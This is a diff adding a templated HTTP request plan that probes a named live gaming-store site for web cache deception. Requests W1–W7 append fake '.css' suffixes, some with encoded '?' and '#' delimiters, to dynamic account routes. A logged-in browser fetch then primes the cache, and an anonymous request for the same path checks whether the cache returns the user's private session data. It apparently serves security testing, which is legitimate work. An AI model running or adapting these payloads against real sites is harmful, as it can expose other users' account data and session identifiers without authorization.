@@ -1,0 +1,47 @@
+# srv-02 — WCD on post-fix routes + %3F/%23 delimiters. W1-W7 anon curl --path-as-is, no cookies, >=2 s apart.
+### W1
+GET /en/getDataLayer/igqa{{N5}}.css HTTP/1.1
+Host: www.instant-gaming.com
+User-Agent: {{UA}}
+
+### W2
+GET /en/getDataLayer%3Figqa{{N5}}.css HTTP/1.1
+Host: www.instant-gaming.com
+User-Agent: {{UA}}
+
+### W3
+GET /en/getDataLayer%23igqa{{N5}}.css HTTP/1.1
+Host: www.instant-gaming.com
+User-Agent: {{UA}}
+
+### W4
+GET /en/settings/%3Figqa{{N6}}.css HTTP/1.1
+Host: www.instant-gaming.com
+User-Agent: {{UA}}
+
+### W5
+GET /en/settings/%23igqa{{N6}}.css HTTP/1.1
+Host: www.instant-gaming.com
+User-Agent: {{UA}}
+
+### W6
+GET /en/partnership/igqa{{N7}}.css HTTP/1.1
+Host: www.instant-gaming.com
+User-Agent: {{UA}}
+
+### W7
+GET /en/discord/me/igqa{{N7}}.css HTTP/1.1
+Host: www.instant-gaming.com
+User-Agent: {{UA}}
+
+### W8 (conditional) — CDP window C, logged in as D, in-page:
+# fetch('{{W_POSITIVE_PATH}}',{credentials:'include'}).then(async r=>({s:r.status,cc:r.headers.get('cache-control'),cf:r.headers.get('cf-cache-status'),b:(await r.text()).slice(0,400)}))
+# oracle: 200 + public + MISS + D marker (usid / gamer-26e8c53)
+
+### W9 (conditional) — anon curl, no cookies, same exact path
+GET {{W_POSITIVE_PATH}} HTTP/1.1
+Host: www.instant-gaming.com
+User-Agent: {{UA}}
+
+### cleanup
+# D: site logout in window C (server revokes auto; usid/PHPSESSID rotate). Record the cached path in evidence.
